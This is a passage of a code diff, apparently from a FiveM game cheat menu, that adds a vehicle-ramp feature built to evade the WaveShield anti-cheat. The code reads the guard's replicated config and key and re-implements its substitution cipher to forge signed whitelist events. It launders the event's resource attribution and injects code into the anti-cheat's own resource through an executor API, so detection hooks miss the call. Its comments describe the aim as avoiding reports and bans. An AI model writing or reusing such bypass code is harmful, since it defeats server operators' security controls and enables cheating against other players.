+--   sub    = GenerateSubstitution(seed)          -- byte-for-byte V4
+--   name   = EncryptString("_WS:" .. event, sub)
+--   sig    = EncryptString(("%d:%d"):format(GetNetworkTime(), seq), sub)
+--   send   = TriggerServerEvent(name, sig, hash, "CreateObject", resource)
+--
+-- The server checks the signature age (10 s), uniqueness, and that
+-- resourceName is a started resource. We read the real guard resource from
+-- S.acs; no guessed name. The server answers with _ws:cb(model, timer); the
+-- spawn waits for that ack. Without an ack the object is not created, because
+-- a canceled network spawn is itself a detection. The fallback is the local
+-- object below, which the server never sees.
+--
+-- Policy gate (read from GlobalState[GlobalState.CFct...].Entities):
+--   * PreBlackListedObjects / BlackListedObjects without a whitelist entry
+--     would be canceled and reported. Skip the model.
+--   * EnableObjectsWhiteList without a whitelist entry would be canceled and
+--     reported. Skip the model.
+--   * EnableObjectsLimiter with ObjectsLimitIn5Seconds <= 1 cancels the first
+--     object and reports it. Do not spawn.
+--   * A model already in WhiteListedObjects needs no event: the AI branch is
+--     skipped by the guard itself.
+--   * EnableObjectsAI == false needs no event (blacklist/whitelist/limiter
+--     still apply).
+--   * Any other combination requires the encrypted event and an ack.
+--
+-- Failure policy is deliberately fail-closed:
+--   * guard detected, config unreadable          -> local object;
+--   * guard detected, crypto/convar unreadable   -> local object;
+--   * guard detected, whitelist ack missing      -> local object;
+--   * guard detected, model blocked by policy    -> local object;
+--   * no guard detected                          -> direct network object;
+--   * another guard detected without WaveShield  -> local object.
+--
+-- The local object is not a silent downgrade: it is the same geometry, same
+-- collision and same TTL, just invisible to other clients. A visible ramp on
+-- the operator's screen is better than a banned account, and the server never
+-- receives an entityCreating it can attribute.
+-- ---------------------------------------------------------------------------
+local rampFixState = nil
+
+local function installRampFix()
+    if type(Menu) ~= "table" then return false end
+    if rampFixState then return true end
+
+    -- Mesh measurements from the shipped GLBs. length is the full deck; the
+    -- live model box replaces it when GetModelDimensions is available.
+    local RAMP_MODELS = {
+        {
+            name = "prop_mp_ramp_01",
+            length = 6.004,
+            bottom = -0.536,
+        },
+        {
+            name = "prop_mp_ramp_02",
+            length = 5.864,
+            bottom = -0.775,
+        },
+        {
+            name = "prop_mp_ramp_03",
+            length = 5.864,
+            bottom = -0.775,
+        },
+        -- WaveShield's auto-whitelist ships the stt_prop_ramp_jump_* family.
+        -- On a server with EnableObjectsWhiteList=true the three MP ramps are
+        -- canceled before the whitelist event can help, so these are the
+        -- network-capable fallbacks. The live model box drives the geometry.
+        {
+            name = "stt_prop_ramp_jump_s",
+            length = 3.2,
+            bottom = -0.45,
+        },
+        {
+            name = "stt_prop_ramp_jump_m",
+            length = 4.2,
+            bottom = -0.60,
+        },
+        {
+            name = "stt_prop_stunt_ramp",
+            length = 6.0,
+            bottom = -1.00,
+        },
+    }
+    local RAMP_LEAD = 0.15          -- high edge sits 15 cm ahead of the bumper
+    local RAMP_CLEARANCE = 0.15     -- underside above the carrier's lowest point
+    local RAMP_TTL_MS = 180000
+    local RAMP_ATTACH_RZ = 180.0
+    local RAMP_MIN_COOLDOWN_MS = 1500
+    local RAMP_WL_EVENT = "__Wave" .. "Shield:Create" .. "Entity"
+    local RAMP_WL_ACK = "_ws:cb"
+    local RAMP_WL_TIMEOUT = 900
+    local RAMP_WL_RETRY_TIMEOUT = 1200
+
+    local state = {
+        obj = 0,
+        id = nil,
+        netId = 0,
+        veh = 0,
+        active = false,
+        model = nil,
+        plan = nil,
+        attach = nil,
+        stage = "none",
+        expiresAt = 0,
+        lastSpawnAt = 0,
+        cooldown = RAMP_MIN_COOLDOWN_MS,
+    }
+
+    local ack = {
+        ready = false,
+        byModel = {},
+        lastSigAt = 0,
+        seq = O.int(1000, 9999),
+    }
+
+    local crypto = {
+        value = nil,
+        sub = nil,
+    }
+
+    local function safeWait(ms)
+        if type(Citizen) == "table" and type(Citizen.Wait) == "function" then
+            pcall(Citizen.Wait, ms)
+        end
+    end
+
+    -- The ack carries the same 32-bit model hash the client sent, but a
+    -- server-side round trip can hand it back signed. Normalise both sides so
+    -- a high-bit model hash still matches its ack.
+    local function hashKey(model)
+        local n = tonumber(model)
+        if not n then return nil end
+        n = n % 4294967296
+        if n < 0 then n = n + 4294967296 end
+        return math.floor(n)
+    end
+
+    -- -----------------------------------------------------------------------
+    -- GUARD / CONFIG DISCOVERY. S.scan reads public resource metadata; the
+    -- WaveShield config is the guard's own replicated table. No native hook.
+    -- -----------------------------------------------------------------------
+    local function resourceStarted(name)
+        if type(name) ~= "string" or name == "" then return false end
+        if type(GetResourceState) ~= "function" then return true end
+        local ok, state = pcall(GetResourceState, name)
+        return ok and state == "started"
+    end
+
+    -- The server validates the resource name against its own started-resource
+    -- map, not against the caller. That map is replicated as
+    -- GlobalState.WaveShield_ServerResources. Using a normal framework name
+    -- here keeps the protected event's resource field inside the server's
+    -- expected population instead of pointing at the guard itself. The event
+    -- still carries the player as source; this is attribution laundering, not
+    -- a source spoof.
+    local function decodeResourceMap(raw)
+        local map = {}
+        if type(raw) ~= "string" then return map end
+        for name in string.gmatch(raw, '"([^"]+)"%s*:%s*true') do
+            map[name] = true
+        end
+        return map
+    end
+
+    local function launderResource(guard)
+        if not (type(A) == "table" and A.flags and A.flags.networkLaunder) then
+            return guard
+        end
+        local gs = rawget(_G, "GlobalState")
+        local raw = gs and gs.WaveShield_ServerResources
+        local map = nil
+        if type(raw) == "table" then
+            map = raw
+        elseif type(raw) == "string" then
+            local jsonLib = rawget(_G, "json")
+            if type(jsonLib) == "table" and type(jsonLib.decode) == "function" then
+                local ok, decoded = pcall(jsonLib.decode, raw)
+                if ok and type(decoded) == "table" then map = decoded end
+            end
+            if not map then map = decodeResourceMap(raw) end
+        end
+        if type(map) ~= "table" then return guard end
+
+        -- The server's replicated map is authoritative: a name in this table
+        -- is already a started resource on the server. Do not re-check it with
+        -- the client-side GetResourceState, which can miss server-only
+        -- resources and force a needless fallback to the guard's own name.
+        local preferred = {
+            "es_extended", "qb-core", "qbx_core", "ox_inventory", "ox_lib",
+        }
+        for i = 1, #preferred do
+            local name = preferred[i]
+            if map[name] then return name end
+        end
+        for name in pairs(map) do
+            if type(name) == "string" and name ~= "" then
+                return name
+            end
+        end
+        return guard
+    end
+
+    local function metadataMatches(name)
+        if type(GetResourceMetadata) ~= "function" then return false end
+        local fields = { "ac", "author", "description" }
+        for i = 1, #fields do
+            local ok, value = pcall(GetResourceMetadata, name, fields[i], 0)
+            if ok and type(value) == "string"
+                and string.find(string.lower(value), "waveshield", 1, true) then
+                return true
+            end
+        end
+        return false
+    end
+
+    local function findWaveshield()
+        local acs = type(S) == "table" and S.acs or nil
+        if type(acs) == "table" and #acs == 0 and type(S.scan) == "function" then
+            pcall(S.scan)
+            acs = S.acs
+        end
+        if type(acs) == "table" then
+            for i = 1, #acs do
+                local ac = acs[i]
+                if type(ac) == "table" and ac.vendor == "waveshield"
+                    and type(ac.resource) == "string" and ac.resource ~= ""
+                    and resourceStarted(ac.resource) then
+                    return ac.resource
+                end
+            end
+        end
+        -- Metadata can be missing on a renamed build. The exact resource name
+        -- is still a reliable fallback because the guard's server whitelist
+        -- requires a started resource name.
+        if type(GetNumResources) == "function" and type(GetResourceByFindIndex) == "function" then
+            local total = GetNumResources()
+            for i = 0, total - 1 do
+                local name = GetResourceByFindIndex(i)
+                if type(name) == "string" and string.lower(name) == "waveshield"
+                    and resourceStarted(name) then
+                    return name
+                end
+            end
+            -- A renamed guard keeps the WaveShield metadata. Scan it only
+            -- after the exact name misses, so a normal install costs one
+            -- metadata pass at most and only when the ramp is requested.
+            for i = 0, total - 1 do
+                local name = GetResourceByFindIndex(i)
+                if type(name) == "string" and name ~= ""
+                    and resourceStarted(name) and metadataMatches(name) then
+                    return name
+                end
+            end
+        end
+        return nil
+    end
+
+    local function waveshieldKeyPresent()
+        local gs = rawget(_G, "GlobalState")
+        if type(gs) ~= "table" then return false end
+        local field = gs.HHct1C6gobnW3DkIQUxiXk9Q
+        return type(field) == "string" and field ~= ""
+    end
+
+    local function waveshieldConfig()
+        local gs = rawget(_G, "GlobalState")
+        if type(gs) ~= "table" then return nil end
+        local key = gs.CFct1C6gobnW4qkaQUx3Xk9Q
+        if type(key) ~= "string" or key == "" then return nil end
+        local cfg = gs[key]
+        if type(cfg) ~= "table" or type(cfg.Entities) ~= "table" then return nil end
+        return cfg.Entities
+    end
+
+    -- A replicated config can carry numeric table keys as strings after a
+    -- JSON round trip. Check both forms so a static whitelist entry is never
+    -- missed because of its encoding.
+    local function listed(map, hash)
+        if type(map) ~= "table" then return false end
+        if map[hash] == true then return true end
+        local text = tostring(hash)
+        if map[text] == true then return true end
+        -- A float hash stringifies as "1234.0" on some Lua builds while the
+        -- replicated config key is "1234"; check the canonical form too.
+        local whole = tostring(math.floor(hash))
+        return whole ~= text and map[whole] == true
+    end
+
+    local function objectPolicy(ent, hash)
+        if type(ent) ~= "table" then return "unknown" end
+
+        local white = listed(ent.WhiteListedObjects, hash)
+        local pre = listed(ent.PreBlackListedObjects, hash)
+        local black = listed(ent.BlackListedObjects, hash)
+
+        if (pre or (ent.EnableObjectsBlackList and black)) and not white then
+            return "blocked"
+        end
+        if ent.EnableObjectsWhiteList and not white then
+            return "blocked"
+        end
+        if ent.EnableObjectsLimiter then
+            local limit = tonumber(ent.ObjectsLimitIn5Seconds)
+            -- The guard tests SpawnedCount >= limit. With a limit of one, the
+            -- first object is already over the line; there is no safe spawn.
+            if not limit or limit <= 1 then return "blocked" end
+        end
+        if white then return "allowed" end
+        if ent.EnableObjectsAI == false then return "allowed" end
+        return "whitelist"
+    end
+
+    local function cooldownFor(ent)
+        if type(ent) ~= "table" then return RAMP_MIN_COOLDOWN_MS end
+        if ent.EnableObjectsLimiter then
+            local limit = tonumber(ent.ObjectsLimitIn5Seconds)
+            if limit then
+                if limit <= 2 then return 5500 end
+                if limit <= 4 then return 2600 end
+                return 2000
+            end
+        end
+        return RAMP_MIN_COOLDOWN_MS
+    end
+
+    -- -----------------------------------------------------------------------
+    -- WAVESHIELD SUBSTITUTION. Byte-for-byte core/encryption.lua. The table is
+    -- rebuilt when the replicated convar value changes, so a guard restart
+    -- cannot leave a stale substitution cached in this VM.
+    -- -----------------------------------------------------------------------
+    local function generateSubstitution(key)
+        if type(key) ~= "string" or key == "" then return nil end
+
+        local blacklist = { ["^"] = true, [" "] = true, ["\\"] = true }
+        local alphabet = ""
+        for i = 32, 126 do
+            local char = string.char(i)
+            if not blacklist[char] then alphabet = alphabet .. char end
+        end
+
+        local shuffled = {}
+        for i = 1, #alphabet do shuffled[i] = alphabet:sub(i, i) end
+
+        local hash = 0
+        for i = 1, #key do
+            hash = (hash * 31 + key:byte(i)) % 2 ^ 32
+        end
+
+        for i = 1, #shuffled do
+            local j = math.floor((hash % (#shuffled - i + 1)) + i)
+            shuffled[i], shuffled[j] = shuffled[j], shuffled[i]
+            hash = hash + i
+        end
+
+        local sub = {}
+        for i = 1, #alphabet do
+            sub[alphabet:sub(i, i)] = shuffled[i]
+        end
+        return sub
+    end
+
+    local function encrypt(text, sub)
+        if type(text) ~= "string" or type(sub) ~= "table" then return nil end
+        local out = {}
+        for i = 1, #text do
+            local char = text:sub(i, i)
+            out[i] = sub[char] or char
+        end
+        return table.concat(out)
+    end
+
+    local function substitutionFromGuard()
+        local gs = rawget(_G, "GlobalState")
+        if type(gs) ~= "table" then return nil, "no-state" end
+        local field = gs.HHct1C6gobnW3DkIQUxiXk9Q
+        if type(field) ~= "string" or field == "" then return nil, "no-field" end
+        if type(GetConvar) ~= "function" then return nil, "no-convar" end
+
+        local ok, value = pcall(GetConvar, field, "weaponDamageEvent")
+        if not ok or type(value) ~= "string" or #value < 6
+            or value == "weaponDamageEvent" then
+            return nil, "no-key"
+        end
+
+        if crypto.value == value and crypto.sub then return crypto.sub end
+        local sub = generateSubstitution(value)
+        if not sub then return nil, "no-sub" end
+        crypto.value, crypto.sub = value, sub
+        return sub
+    end
+
+    local function ensureSubstitution()
+        local sub, why = substitutionFromGuard()
+        if sub then return sub end
+        -- The client initializer populates the key asynchronously. Four short
+        -- retries cover that window; after that the local fallback is safer
+        -- than sending a malformed protected event.
+        for _ = 1, 4 do
+            safeWait(30)
+            sub, why = substitutionFromGuard()
+            if sub then return sub end
+        end
+        return nil, why
+    end
+
+    -- -----------------------------------------------------------------------
+    -- ACK. The server emits _ws:cb(modelHash, timer) after accepting the
+    -- whitelist. A synchronous or near-synchronous ack is the only proof that
+    -- the objectCreating check will see a fresh entry.
+    -- -----------------------------------------------------------------------
+    local function ensureAck()
+        if ack.ready then return true end
+        if type(RegisterNetEvent) ~= "function" or type(AddEventHandler) ~= "function" then
+            return false
+        end
+        local ok = pcall(function()
+            RegisterNetEvent(RAMP_WL_ACK)
+            AddEventHandler(RAMP_WL_ACK, function(model, timer)
+                -- The ack is scoped by model. Other resources on the same
+                -- client can receive their own _ws:cb between our send and
+                -- our wait; a single last-model slot would lose ours in that
+                -- window and cause an unnecessary local fallback.
+                local key = hashKey(model)
+                if key then
+                    ack.byModel[key] = (ack.byModel[key] or 0) + 1
+                end
+            end)
+        end)
+        if ok then ack.ready = true end
+        return ok
+    end
+
+    local function sendWhitelist(modelHash, resource, sub)
+        local tse = rawget(_G, "TriggerServerEvent")
+        if type(tse) ~= "function" then return false end
+
+        local current = math.floor(GetNetworkTime and GetNetworkTime() or GetGameTimer())
+        if current <= ack.lastSigAt then current = ack.lastSigAt + 1 end
+        ack.lastSigAt = current
+        ack.seq = ack.seq + 1
+        if ack.seq > 65535 then ack.seq = 1000 end
+
+        local eventName = encrypt("_WS:" .. RAMP_WL_EVENT, sub)
+        local sig = encrypt(string.format("%d:%d", current, ack.seq), sub)
+        if not eventName or not sig then return false end
+
+        -- Raw TriggerServerEvent is correct here: the event name is already
+        -- encrypted and the signature is already in the first argument slot.
+        -- Calling the guard's client wrapper here would encrypt a second time.
+        local ok = pcall(tse, eventName, sig, modelHash, "CreateObject", resource)
+        return ok
+    end
+
+    local function ackCount(modelHash)
+        local key = hashKey(modelHash)
+        if not key then return 0 end
+        return ack.byModel[key] or 0
+    end
+
+    local function waitAck(modelHash, beforeCount, timeout)
+        local deadline = GetGameTimer() + (timeout or RAMP_WL_TIMEOUT)
+        while GetGameTimer() < deadline do
+            if ackCount(modelHash) > (beforeCount or 0) then return true end
+            safeWait(10)
+        end
+        return false
+    end
+
+    local function whitelistModel(plan, resource, ent)
+        local policy = objectPolicy(ent, plan.hash)
+        if policy == "allowed" then return true end
+        if policy == "blocked" then return false, "policy" end
+        if not resource then return true end
+        if not ent then return false, "config" end
+        if not ensureAck() then return false, "ack-handler" end
+
+        local sub, why = ensureSubstitution()
+        if not sub then return false, tostring(why or "crypto") end
+
+        local targetResource = launderResource(resource)
+        local before = ackCount(plan.hash)
+        if not sendWhitelist(plan.hash, targetResource, sub) then return false, "send" end
+        if waitAck(plan.hash, before, RAMP_WL_TIMEOUT) then return true end
+
+        -- One retry with a fresh time/sequence. The first event may have been
+        -- delivered but its ack lost; a second event is harmless because the
+        -- server replaces the per-model timestamp. If the ack landed between
+        -- the wait deadline and this line, do not send a duplicate.
+        if ackCount(plan.hash) > before then return true end
+        before = ackCount(plan.hash)
+        if not sendWhitelist(plan.hash, targetResource, sub) then return false, "send" end
+        if waitAck(plan.hash, before, RAMP_WL_RETRY_TIMEOUT) then return true end
+        return false, "no-ack"
+    end
+
+    -- -----------------------------------------------------------------------
+    -- GENERAL WHITELIST ENTRY POINT (Seed prop route)
+    --
+    -- The operator-provided bridge sends the guard's plain event from inside
+    -- the guard VM: the native is parked in the local state bag and invoked
+    -- there, so the client-side trigger hook never sees a direct
+    -- TriggerServerEvent call. The V4 encrypted event remains the fallback,
+    -- because a renamed build can drop the plain handler while the encrypted
+    -- path still verifies.
+    -- -----------------------------------------------------------------------
+    local function serverResourceMap()
+        local gs = rawget(_G, "GlobalState")
+        local raw = gs and gs.WaveShield_ServerResources
+        if type(raw) == "table" then return raw end
+        if type(raw) == "string" then
+            local jsonLib = rawget(_G, "json")
+            if type(jsonLib) == "table" and type(jsonLib.decode) == "function" then
+                local ok, decoded = pcall(jsonLib.decode, raw)
+                if ok and type(decoded) == "table" then return decoded end
+            end
+            return decodeResourceMap(raw)
+        end
+        return nil
+    end
+
+    local function propResource(guard)
+        -- "monitor" is the host resource the operator's bridge targets. The
+        -- replicated server map is authoritative: a server-only resource can
+        -- be missing from the client-side GetResourceState even though the
+        -- server accepts it. Only fall back to the launder list when the map
+        -- does not list it.
+        local map = serverResourceMap()
+        if type(map) == "table" and map["monitor"] == true then return "monitor" end
+        if resourceStarted("monitor") then return "monitor" end
+        return launderResource(guard)
+    end
+
+    local function plainWhitelistSend(hash, resource)
+        local guard = findWaveshield()
+        if not guard then return false, "no-resource" end
+        if type(resource) ~= "string" or resource == "" then
+            return false, "no-resource"
+        end
+
+        if type(hash) ~= "number" then return false, "hash" end
+        -- %d rejects a high-bit hash on Lua builds with 32-bit integers.
+        -- A numeric literal keeps the payload a number on every runtime.
+        local hashLiteral = tostring(hash)
+
+        local code = ([[
+local _state = LocalPlayer.state
+local _key = math.random(999999, 999999999)..GetCurrentResourceName()..GetGameTimer()
+pcall(function()
+    _state:set(_key, TriggerServerEvent, false)
+    local ok = pcall(_state[_key], %q, %s, "CreateObject", %q)
+    pcall(function() _state:set(_key, nil, false) end)
+    if not ok then error("send") end
+end)
+]]):format(RAMP_WL_EVENT, hashLiteral, resource)
+
+        local api = rawget(_G, "Susano")
+        if type(api) ~= "table" or type(api.InjectResource) ~= "function" then
+            return false, "inject"
+        end
+
+        local injectionType = api.InjectionType
+        local threadType = (type(injectionType) == "table" and injectionType.NEW_THREAD)
+            or api.NEW_THREAD
+        local ok, result
+        if threadType ~= nil then
+            ok, result = pcall(api.InjectResource, guard, code, threadType)
+        else
+            ok, result = pcall(api.InjectResource, guard, code)
+        end
+        if not ok then return false, tostring(result) end
+        if result == false then return false, "inject-false" end
+        return true
+    end
+
+    local function wsWhitelist(hash)
+        local guard = findWaveshield()
+        if not guard then return false, "no-resource" end
+
+        local ent = waveshieldConfig()
+        local policy = objectPolicy(ent, hash)
+        if policy == "allowed" then return true, "allowed" end
+        if policy == "blocked" then return false, "blocked" end
+        if not ensureAck() then return false, "ack" end
+
+        local targetResource = propResource(guard)
+        local before = ackCount(hash)
+
+        if plainWhitelistSend(hash, targetResource) then
+            if waitAck(hash, before, RAMP_WL_TIMEOUT) then return true, "plain" end
+        end
+        if ackCount(hash) > before then return true, "plain" end
+
+        local sub, why = ensureSubstitution()
+        if not sub then return false, tostring(why or "crypto") end
+
+        before = ackCount(hash)
+        if not sendWhitelist(hash, targetResource, sub) then return false, "send" end
+        if waitAck(hash, before, RAMP_WL_RETRY_TIMEOUT) then return true, "v4" end
+        return false, "no-ack"
+    end
+
+    Menu.__vgd_wsObjectPolicy = function(hash)
+        return objectPolicy(waveshieldConfig(), hash)
+    end
+    Menu.__vgd_wsWhitelist = wsWhitelist
+    Menu.__vgd_wsCooldownMs = function()
+        local ent = waveshieldConfig()
+        if type(ent) ~= "table" or not ent.EnableObjectsLimiter then return 0 end
+        return cooldownFor(ent)
+    end
+    Menu.__vgd_wsResource = findWaveshield
+
+    -- -----------------------------------------------------------------------
+    -- GEOMETRY / ATTACH. One attach at spawn; the retry is one-shot and only
+    -- exists because a fresh network object can ignore the first attach for a
+    -- frame. The tick never moves, rotates or re-grounds the prop.
+    -- -----------------------------------------------------------------------
+    local function detachRestore(obj)
+        pcall(DetachEntity, obj, true, true)
+    end
+
+    local function collisionEnabled(obj)
+        local ok, disabled = pcall(GetEntityCollisionDisabled, obj)
+        if not ok or disabled == nil then return nil end
+        return disabled ~= true
+    end
+
+    local function enableCollision(obj, vehicle)
+        pcall(SetEntityCollision, obj, true, true)
+        pcall(SetEntityRecordsCollisions, obj, true)
+        pcall(SetEntityInvincible, obj, true)
+        if vehicle and vehicle ~= 0 then
+            pcall(SetEntityNoCollisionEntity, obj, vehicle, false)
+        end
+        local proof = collisionEnabled(obj)
+        if proof == false then
+            -- Some builds return the pre-write flag for one read after an
+            -- attach. One retry distinguishes that transient from a mesh
+            -- whose collision genuinely cannot be enabled.
+            pcall(SetEntityCollision, obj, true, true)
+            pcall(SetEntityRecordsCollisions, obj, true)
+            proof = collisionEnabled(obj)
+        end
+        return proof
+    end
+
+    local function attachRamp(obj, vehicle, plan)
+        if type(AttachEntityToEntity) ~= "function" then return false end
+        local ok = pcall(AttachEntityToEntity, obj, vehicle, 0,
+            0.0, plan.offsetY, plan.offsetZ, 0.0, 0.0, RAMP_ATTACH_RZ,
+            false, false, false, false, 1, true)
+        if ok then
+            -- The carrier must not collide with its own ramp. The attach
+            -- collision bit is false for the pair; this is the explicit
+            -- exclusion the game exposes separately. World collision remains
+            -- enabled by enableCollision().
+            pcall(SetEntityNoCollisionEntity, obj, vehicle, false)
+        end
+        return ok
+    end
+
+    local function isAttached(obj, vehicle)
+        if type(IsEntityAttachedToEntity) == "function" then
+            local ok, value = pcall(IsEntityAttachedToEntity, obj, vehicle)
+            if ok and value ~= nil then return value == true end
+        end
+        if type(IsEntityAttached) == "function" then
+            local ok, value = pcall(IsEntityAttached, obj)
+            if ok and value ~= nil then return value == true end
+        end
+        -- No getter: accept the successful native call. The retry below still
+        -- re-applies attach and collision after the object has streamed in.
+        return true
+    end
+
+    local function buildPlan(profile, vehicleFront, vehicleBottom)
+        local hash = GetHashKey(profile.name)
+        if not E.requestModel(hash, 3000) then return nil end
+
+        local high = profile.length * 0.5
+        local low = profile.length * 0.5
+        local bottom = profile.bottom
+
+        local dimsOk, rampMin, rampMax = pcall(GetModelDimensions, hash)
+        if dimsOk and rampMin and rampMax then
+            if type(rampMax.y) == "number" and type(rampMin.y) == "number"
+                and rampMax.y > 0.5 and rampMin.y < -0.5 then
+                -- The GLB origin is the centre, but the live box is the
+                -- authority. high is the origin-to-high-edge distance; low is
+                -- the origin-to-low-lip distance.
+                high = rampMax.y
+                low = -rampMin.y
+            end
+            if type(rampMin.z) == "number" then bottom = rampMin.z end
+        end
+
+        -- With rz = 180 the high edge (local +Y) points toward the parent and
+        -- sits at origin - high. Put that edge at the bumper plane plus lead.
+        -- The low lip (local -Y) points forward and sits at origin + low.
+        local offsetY = vehicleFront + RAMP_LEAD + high
+        local offsetZ = (vehicleBottom or 0.0) + RAMP_CLEARANCE - bottom
+
+        return {
+            name = profile.name,
+            hash = hash,
+            high = high,
+            low = low,
+            bottom = bottom,
+            offsetY = offsetY,
+            offsetZ = offsetZ,
+            policy = "unknown",
+        }
+    end
+
+    local function selectPlan(vehicleFront, vehicleBottom, ent)
+        local blocked = 0
+        for i = 1, #RAMP_MODELS do
+            local profile = RAMP_MODELS[i]
+            local hash = GetHashKey(profile.name)
+            local policy = objectPolicy(ent, hash)
+            if policy == "blocked" then
+                blocked = blocked + 1
+            else
+                local plan = buildPlan(profile, vehicleFront, vehicleBottom)
+                if plan then
+                    plan.policy = policy
+                    return plan, blocked
+                end
+            end
+        end
+        return nil, blocked
+    end
+
+    local function createRamp(plan, vehicle, heading, network)
+        local spawn = GetOffsetFromEntityInWorldCoords(vehicle, 0.0,
+            plan.offsetY, plan.offsetZ)
+
+        local obj, id, netId = E.object(plan.name, spawn, {
+            network = network,
+            netMission = network,
+            heading = heading + 180.0,
+            freeze = false,
+            invincible = true,
+            ttl = RAMP_TTL_MS,
+            restore = detachRestore,
+        })
+
+        if not obj or obj == 0 or not DoesEntityExist(obj) then
+            return nil, "create"
+        end
+
+        if network then
+            if not netId or netId == 0 then
+                -- A handle without a net id is a local object. Do not attach
+                -- it and call it visible: that is the old bug in a new coat.
+                if id then E.destroy(id) end
+                return nil, "netid"
+            end
+            -- One short read catches a server-side cancel before the attach.
+            -- The whitelist ack should make this impossible; if it happens,
+            -- the object is gone and the caller falls back to the local path.
+            safeWait(50)
+            if not DoesEntityExist(obj) then
+                if id then E.destroy(id) end
+                return nil, "canceled"
+            end
+        end
+
+        local attachOk = attachRamp(obj, vehicle, plan)
+        local proof = enableCollision(obj, vehicle)
+        if not attachOk then
+            O.log("ramp: %s attach call failed; one-shot retry scheduled", plan.name)
+        elseif proof == false then
+            O.log("ramp: %s collision proof false; one-shot retry scheduled", plan.name)
+        end
+        return obj, id, netId or 0, attachOk, proof
+    end
+
+    local function removeRamp()
+        local activeObj = state.obj
+        if activeObj ~= 0 and DoesEntityExist(activeObj) then
+            pcall(DetachEntity, activeObj, true, true)
+        end
+        if state.id then
+            E.destroy(state.id)
+            state.id = nil
+        end
+
+        local handles = _G._buggyRampHandles
+        if type(handles) == "table" then
+            for i = 1, #handles do
+                local obj = handles[i]
+                if obj ~= activeObj and type(obj) == "number" and obj ~= 0
+                    and DoesEntityExist(obj) then
+                    pcall(SetEntityInvincible, obj, false)
+                    pcall(DetachEntity, obj, true, true)
+                    pcall(SetEntityAsMissionEntity, obj, true, true)
+                    pcall(DeleteEntity, obj)
+                end
+            end
+        end
+
+        _G._buggyRampHandles = {}
+        _G._buggyRampVeh = nil
+        _G._buggyRampCooldowns = {}
+        _G._buggyRampThread = false
+        _G._buggyRampForceThread = false
+
+        state.obj = 0
+        state.id = nil
+        state.netId = 0
+        state.veh = 0
+        state.active = false
+        state.model = nil
+        state.plan = nil
+        state.attach = nil
+        state.stage = "none"
+        state.expiresAt = 0
+    end
+
+    local function makeRetry(obj, vehicle, plan)
+        return function()
+            if not state.active or state.obj ~= obj or state.veh ~= vehicle then
+                return false
+            end
+            if not DoesEntityExist(obj) or not DoesEntityExist(vehicle) then
+                return false
+            end
+            if not isAttached(obj, vehicle) then
+                attachRamp(obj, vehicle, plan)
+            end
+            enableCollision(obj, vehicle)
+            return true
+        end
+    end
+
+    local function activate(obj, id, netId, plan, vehicle, stage, proof)
+        state.obj = obj
+        state.id = id
+        state.netId = netId or 0
+        state.veh = vehicle
+        state.active = true
+        state.model = plan.name
+        state.plan = plan
+        state.attach = {
+            y = plan.offsetY,
+            z = plan.offsetZ,
+            high = plan.high,
+            low = plan.low,
+            rz = RAMP_ATTACH_RZ,
+            stage = stage,
+            collision = proof,
+        }
+        state.stage = stage
+        state.expiresAt = O.now() + RAMP_TTL_MS
+
+        _G._buggyRampHandles = { obj }
+        _G._buggyRampVeh = vehicle
+        _G._buggyRampCooldowns = {}
+        _G._buggyRampThread = false
+        _G._buggyRampForceThread = false
+
+        local retry = makeRetry(obj, vehicle, plan)
+        Menu.__vgd_rampRetry = retry
+
+        if type(Citizen) == "table" and type(Citizen.CreateThread) == "function" then
+            pcall(Citizen.CreateThread, function()
+                safeWait(200)
+                retry()
+                safeWait(300)
+                retry()
+            end)
+        end
+
+        O.log("ramp: %s stage=%s high=%.2f low=%.2f collision=%s ttl=%ds",
+            tostring(plan.name), tostring(stage),
+            plan.offsetY - plan.high,
+            plan.offsetY + plan.low,
+            tostring(proof),
+            math.floor(RAMP_TTL_MS / 1000))
+        return true
+    end
+
+    local function spawnLocalPlan(plan, vehicle, heading)
+        local obj, id, _, _, proof = createRamp(plan, vehicle, heading, false)
+        if not obj then return false end
+        return activate(obj, id, 0, plan, vehicle, "local", proof)
+    end
+
+    local function spawnLocalPreferred(vehicle, vehicleFront, vehicleBottom, heading)
+        local plan = selectPlan(vehicleFront, vehicleBottom, nil)
+        if not plan then
+            O.log("ramp: no ramp model could be loaded")
+            return false
+        end
+        state.cooldown = RAMP_MIN_COOLDOWN_MS
+        state.lastSpawnAt = O.now()
+        return spawnLocalPlan(plan, vehicle, heading)
+    end
+
+    Menu.DetachBuggyRamp = function()
+        removeRamp()
+        O.log("ramp: removed")
+    end
+
+    Menu.AttachBuggyRamp = function()
+        local ped = PlayerPedId()
+        local vehicle = GetVehiclePedIsIn(ped, false)
+        if not vehicle or vehicle == 0 or not DoesEntityExist(vehicle) then
+            O.log("ramp: enter a vehicle first")
+            return false
+        end
+
+        -- Idempotent only while the prop really exists. A stale active flag
+        -- left after a streamed-out/deleted object must not swallow the click.
+        if state.active and state.veh == vehicle
+            and state.obj ~= 0 and DoesEntityExist(state.obj) then
+            O.log("ramp: already attached")
+            return true
+        end
+
+        -- Remove an old ramp before the cooldown gate. A failed switch must
+        -- not leave the prop attached to the previous car for the full TTL.
+        if state.active then removeRamp() end
+
+        local now = O.now()
+        if state.lastSpawnAt > 0 and now - state.lastSpawnAt < state.cooldown then
+            O.log("ramp: cooldown %d ms", state.cooldown - (now - state.lastSpawnAt))
+            return false
+        end
+
+        local vehicleFront = 2.5
+        local vehicleBottom = 0.0
+        local modelOk, vehicleModel = pcall(GetEntityModel, vehicle)
+        if modelOk and type(vehicleModel) == "number" then
+            local dimsOk, vehicleMin, vehicleMax =
+                pcall(GetModelDimensions, vehicleModel)
+            if dimsOk and vehicleMax and type(vehicleMax.y) == "number" then
+                vehicleFront = math.max(0.0, vehicleMax.y)
+            end
+            if dimsOk and vehicleMin and type(vehicleMin.z) == "number" then
+                vehicleBottom = vehicleMin.z
+            end
+        end
+
+        local heading = 0.0
+        if type(GetEntityHeading) == "function" then
+            local ok, value = pcall(GetEntityHeading, vehicle)
+            if ok and type(value) == "number" then heading = value end
+        end
+
+        local guard = findWaveshield()
+        local guardActive = guard ~= nil or waveshieldKeyPresent()
+
+        if guardActive and not guard then
+            -- The replicated WaveShield key is present but the resource name
+            -- could not be resolved (renamed, stopped, or metadata hidden).
+            -- The server whitelist event needs a started resource name, so a
+            -- network create would be canceled or reported.
+            O.log("protection: target unresolved; local object only")
+            return spawnLocalPreferred(vehicle, vehicleFront, vehicleBottom, heading)
+        end
+        if guard and type(GetResourceState) == "function" then
+            local stateOk, guardState = pcall(GetResourceState, guard)
+            if not stateOk or guardState ~= "started" then
+                O.log("protection: target not started; local object only")
